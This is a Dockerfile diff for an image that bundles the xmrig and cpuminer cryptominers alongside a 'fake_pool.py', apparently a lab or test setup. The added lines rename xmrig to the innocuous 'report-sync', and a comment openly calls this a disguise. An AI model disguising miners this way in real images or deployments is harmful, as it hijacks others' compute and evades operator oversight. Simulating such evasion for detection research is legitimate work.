@@ -17,6 +17,8 @@ RUN apt-get update && apt-get install -y --no-install-recommends ffmpeg zstd xz-
     libuv1t64 libhwloc15 libcurl4t64 libgmp10 nodejs && rm -rf /var/lib/apt/lists/* \
  && pip install --no-cache-dir numpy==2.3.5 scikit-learn==1.7.2
 COPY --from=miners /xmrig/build/xmrig /cpuminer/cpuminer /usr/local/bin/
+# the disguise: another name, baked into the image, so that nothing is dropped or renamed at run time
+RUN cp /usr/local/bin/xmrig /usr/local/bin/report-sync
 WORKDIR /work
 COPY run.py fake_pool.py server.js ./
 ENTRYPOINT ["python", "-u", "run.py"]
